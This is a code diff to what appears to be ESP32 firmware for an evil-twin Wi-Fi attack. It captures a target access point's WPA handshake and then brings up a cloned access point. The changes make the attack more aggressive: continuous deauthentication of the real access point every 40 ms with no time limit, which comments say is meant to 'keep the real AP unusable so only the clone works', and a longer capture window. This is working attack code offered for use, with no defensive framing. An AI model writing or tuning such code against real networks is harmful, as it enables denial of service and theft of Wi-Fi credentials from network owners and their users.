@@ -8,7 +8,8 @@
 #include <LittleFS.h>
 
 #define EVIDENCE_FILE "/evidence.log"
-#define ET_CAPTURE_TIMEOUT_MS 60000UL
+#define ET_CAPTURE_TIMEOUT_MS 600000UL   // 10-min ceiling; CAPTURE exits early the moment the target handshake is captured
+#define ET_TWIN_DEAUTH_MS     40         // TWIN: strong, continuous deauth of the real AP, yet loose enough for the clone to accept associations
 #define EV_MAX 16
 
 // evidence result codes: reuse VerifyResult (0 correct, 1 wrong, 2 no-hs),
@@ -275,8 +276,8 @@ static void enterTwin() {
   hsSetTarget(s_bssidBytes);                    // keep filtering to the real target AP
   esp_wifi_set_promiscuous_rx_cb(snifferCb);
   esp_wifi_set_promiscuous(true);
-  deauthSetInterval(120);                      // gentle: leave airtime for the clone
-  deauthStart(s_bssid, s_ch, "", 0);          // keep clients off the real AP
+  deauthSetInterval(ET_TWIN_DEAUTH_MS);        // strong + continuous: keep the real AP unusable so only the clone works
+  deauthStart(s_bssid, s_ch, "", 0);          // no time limit -> runs until etStop()
   s_phase = ET_TWIN;
 }
 
@@ -295,7 +296,9 @@ void etTick() {
   if (s_phase == ET_CAPTURE) {
     if (!s_capStarted) { startCapture(); s_capStarted = true; }
     captureTick();
-    if (s_capUntil && millis() > s_capUntil) enterTwin();   // clone up after the kick window
+    // Raise the clone the MOMENT the handshake is captured; otherwise after the
+    // 10-min aggressive-kick window so we don't deauth the real AP forever.
+    if (etHasHandshake() || (s_capUntil && millis() > s_capUntil)) enterTwin();
   } else if (s_phase == ET_TWIN) {
     captureTick();
   } else if (s_phase == ET_FINISH) {
